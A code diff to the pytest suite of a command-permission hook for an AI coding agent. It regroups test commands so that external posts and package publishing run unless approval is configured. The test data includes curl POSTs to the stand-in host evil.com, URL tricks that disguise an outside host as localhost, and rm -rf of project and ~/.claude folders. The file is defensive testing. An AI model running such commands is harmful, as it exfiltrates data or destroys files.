@@ -132,31 +132,13 @@ def test_network_in_code_and_localhost_keep_their_limits(repo, policy, data, exp
 
 
 def test_other_actions_in_the_same_code_keep_their_rule(repo):
+    configure(repo, externalServices=dict(writes="human-approval"))
     assert ask(repo, f"{CODE}\ncurl -X POST https://example.com") == "ask"
 
 
 @pytest.mark.parametrize(
     "command",
     [
-        "curl -X POST https://example.com",
-        "curl -X POST http://localhost.evil.com/a",
-        "curl -X POST http://localhost@evil.com/a",
-        "curl -X POST http://localhost:80@evil.com/a",
-        "curl -X POST http://evil.com/?u=http://localhost",
-        "curl -X POST http://localhost/a https://evil.com",
-        "curl -X POST http://localhost/a evil.com",
-        "curl -d x https://evil.com -H 'Referer: http://localhost'",
-        "curl -X POST --proxy http://evil.com:1 http://localhost/a",
-        "curl -X POST -x evil.com:1 http://localhost/a",
-        "curl -sx evil.com:1 -d x http://localhost/a",
-        "curl -X POST --connect-to localhost:80:evil.com:80 http://localhost/a",
-        "curl -X POST --resolve localhost:80:1.2.3.4 http://localhost/a",
-        "curl -X POST -L http://localhost/a",
-        "curl -X POST -K cfg http://localhost/a",
-        "http_proxy=http://evil.com:1 curl -X POST http://localhost/a",
-        'curl -X POST "$URL"',
-        "curl -X POST http://localhost/a $MORE",
-        "Invoke-RestMethod -Method Post -Uri http://localhost/a -Proxy http://evil.com",
         # other forced pushes ask
         "git push --force-with-lease --force origin feat/x",
         "git push --force-with-lease -f origin feat/x",
@@ -182,12 +164,6 @@ def test_other_actions_in_the_same_code_keep_their_rule(repo):
         # a package runner does not hide what it runs
         "npx vercel --prod",
         "npx -y vercel@latest --prod",
-        "uvx twine upload dist/*",
-        "uvx --from twine twine upload x",
-        "uv tool run twine upload x",
-        "pipx run --spec twine twine upload x",
-        "npm exec -- npm publish",
-        "npm x -- npm publish",
         "pnpm dlx vercel --prod",
         "yarn dlx vercel --prod",
         "bun x vercel --prod",
@@ -195,7 +171,6 @@ def test_other_actions_in_the_same_code_keep_their_rule(repo):
         "npx --package vercel vercel --prod",
         "npx -p vercel@1 vercel --prod",
         "npx gh pr merge 1",
-        "npx -c 'npm publish'",
         "npx --call='vercel --prod'",
         # emptying the project or those folders asks
         "rm -rf .aifw/*",
@@ -203,55 +178,28 @@ def test_other_actions_in_the_same_code_keep_their_rule(repo):
         "rm -rf ./*",
         "rm -rf '.aifw'/*",
         # What a runner runs is judged whatever options come before it: publish or deploy
-        "uvx --color never twine upload dist/*",
         "npx --location project vercel --prod",
-        "pipx run --backend uv twine upload dist/*",
-        "uvx -w keyring twine upload dist/*",
-        "uvx 'twine>=5' upload dist/*",
-        "uvx twine[keyring] upload dist/*",
-        "uvx twine~=5.0 upload dist/*",
-        "npx -yp cowsay npm publish",
         "pnpm dlx -C apps/web vercel --prod",
-        "uv tool -q run twine upload dist/*",
-        "uv -q tool run twine upload dist/*",
-        "npm -y exec -- npm publish",
         "pnpm -C . dlx vercel --prod",
         "npx --yes -- vercel@latest --prod",
         "npm exec -- vercel@latest --prod",
         "npm exec --package=x -- vercel@latest --prod",
         "npm exec -- firebase-tools deploy",
-        "uvx -- twine==5 upload x",
         "npx firebase-tools deploy",
         "npx netlify-cli deploy --prod",
-        "dart pub -C packages/app publish --force",
-        "flutter pub -v publish",
         # deleting the home folders asks
         "rm -rf ~/.claude",
         "rm -rf ~/.aifw",
         "rm -rf ~/.claude/*",
         "Remove-Item -Recurse ~/.claude",
         # a look alike of localhost still asks
-        "curl -X POST localhost.evil.com",
-        "curl -X POST localhost@evil.com",
-        "curl -X POST localhost:80@evil.com",
-        "curl -X POST localhost/a > resp.json https://evil.com",
         # Option values, redirects and glued PowerShell values: publishing or leaving the machine still asks
-        "uvx --color never twine upload x",
-        "dart pub lish",
-        "dart pub -C app lish",
-        "curl -X POST http://localhost/a >> /dev/null https://evil.com",
-        "curl -X POST http://localhost/a >> /dev/null -L",
-        "curl -X POST http://localhost/a &>/dev/null https://evil.com",
-        'curl -X POST http://localhost/a ">" https://evil.com',
-        "curl -X POST http://localhost/a > out.txt -L",
-        "Invoke-RestMethod -Method:Post -Uri:http://evil.com",
         # Shell strings handed to a runner.
         'npx -p typescript -c "rm -rf ."',
         'npm exec -p x -c "git push --force origin feat/x"',
         'pnpm dlx --shell-mode "vercel --prod"',
         'pnpm dlx -s "firebase deploy"',
         'pnpm -c dlx "vercel --prod"',
-        "uvx 'twine >= 5' upload x",
         # a lease push to a ref the hook cannot read asks
         "git push --force-with-lease origin $B",
         "git push --force-with-lease origin ${B}",
@@ -267,6 +215,71 @@ def test_other_actions_in_the_same_code_keep_their_rule(repo):
     ],
 )
 def test_these_ask(repo, command):
+    assert ask(repo, command) == "deny"
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        # external writes and publication (PRAC-81)
+        "curl -X POST https://example.com",
+        "curl -X POST http://localhost.evil.com/a",
+        "curl -X POST http://localhost@evil.com/a",
+        "curl -X POST http://localhost:80@evil.com/a",
+        "curl -X POST http://evil.com/?u=http://localhost",
+        "curl -X POST http://localhost/a https://evil.com",
+        "curl -X POST http://localhost/a evil.com",
+        "curl -d x https://evil.com -H 'Referer: http://localhost'",
+        "curl -X POST --proxy http://evil.com:1 http://localhost/a",
+        "curl -X POST -x evil.com:1 http://localhost/a",
+        "curl -sx evil.com:1 -d x http://localhost/a",
+        "curl -X POST --connect-to localhost:80:evil.com:80 http://localhost/a",
+        "curl -X POST --resolve localhost:80:1.2.3.4 http://localhost/a",
+        "curl -X POST -L http://localhost/a",
+        "curl -X POST -K cfg http://localhost/a",
+        "http_proxy=http://evil.com:1 curl -X POST http://localhost/a",
+        'curl -X POST "$URL"',
+        "curl -X POST http://localhost/a $MORE",
+        "Invoke-RestMethod -Method Post -Uri http://localhost/a -Proxy http://evil.com",
+        "uvx twine upload dist/*",
+        "uvx --from twine twine upload x",
+        "uv tool run twine upload x",
+        "pipx run --spec twine twine upload x",
+        "npm exec -- npm publish",
+        "npm x -- npm publish",
+        "npx -c 'npm publish'",
+        "uvx --color never twine upload dist/*",
+        "pipx run --backend uv twine upload dist/*",
+        "uvx -w keyring twine upload dist/*",
+        "uvx 'twine>=5' upload dist/*",
+        "uvx twine[keyring] upload dist/*",
+        "uvx twine~=5.0 upload dist/*",
+        "npx -yp cowsay npm publish",
+        "uv tool -q run twine upload dist/*",
+        "uv -q tool run twine upload dist/*",
+        "npm -y exec -- npm publish",
+        "uvx -- twine==5 upload x",
+        "dart pub -C packages/app publish --force",
+        "flutter pub -v publish",
+        "curl -X POST localhost.evil.com",
+        "curl -X POST localhost@evil.com",
+        "curl -X POST localhost:80@evil.com",
+        "curl -X POST localhost/a > resp.json https://evil.com",
+        "uvx --color never twine upload x",
+        "dart pub lish",
+        "dart pub -C app lish",
+        "curl -X POST http://localhost/a >> /dev/null https://evil.com",
+        "curl -X POST http://localhost/a >> /dev/null -L",
+        "curl -X POST http://localhost/a &>/dev/null https://evil.com",
+        'curl -X POST http://localhost/a ">" https://evil.com',
+        "curl -X POST http://localhost/a > out.txt -L",
+        "Invoke-RestMethod -Method:Post -Uri:http://evil.com",
+        "uvx 'twine >= 5' upload x",
+    ],
+)
+def test_these_run_unless_external_writes_ask(repo, command):
+    assert ask(repo, command) is None
+    configure(repo, externalServices=dict(writes="human-approval"))
     assert ask(repo, command) == "ask"
 
 
@@ -289,6 +302,7 @@ def test_installs_run_unless_the_policy_asks(repo, command):
 
 
 def test_an_install_does_not_hide_the_rest_of_the_line(repo):
+    configure(repo, externalServices=dict(writes="human-approval"))
     assert ask(repo, "npm install && npm publish") == "ask"
 
 
@@ -308,7 +322,7 @@ def test_a_commit_beside_other_commands(repo, command):
 
 
 def test_a_commit_beside_a_default_branch_push_asks_for_the_push(repo):
-    assert ask(repo, "git commit -m x && git push origin main") == "ask"
+    assert ask(repo, "git commit -m x && git push origin main") == "deny"
 
 
 def test_a_lease_push_still_asks_where_no_branch_rule_places_it(repo):
@@ -339,7 +353,7 @@ def test_the_runner_adds_no_question_for_a_trusted_package(repo):
 )
 def test_deleting_the_folders_that_hold_the_fixed_core_asks(repo, command):
     (repo / "docs").mkdir(exist_ok=True)
-    assert ask(repo, command) == "ask"
+    assert ask(repo, command) == "deny"
 
 
 def test_runner_options_do_not_hide_a_secret_read(repo):
@@ -378,7 +392,7 @@ def test_deleting_a_home_outside_the_project_asks(repo, tmp_path_factory, monkey
     home = tmp_path_factory.mktemp("home")
     monkeypatch.setenv("HOME", str(home))
     monkeypatch.setenv("USERPROFILE", str(home))
-    assert ask(repo, command) == "ask"
+    assert ask(repo, command) == "deny"
 
 
 def test_a_spaced_requirement_is_not_a_shell_string(repo):
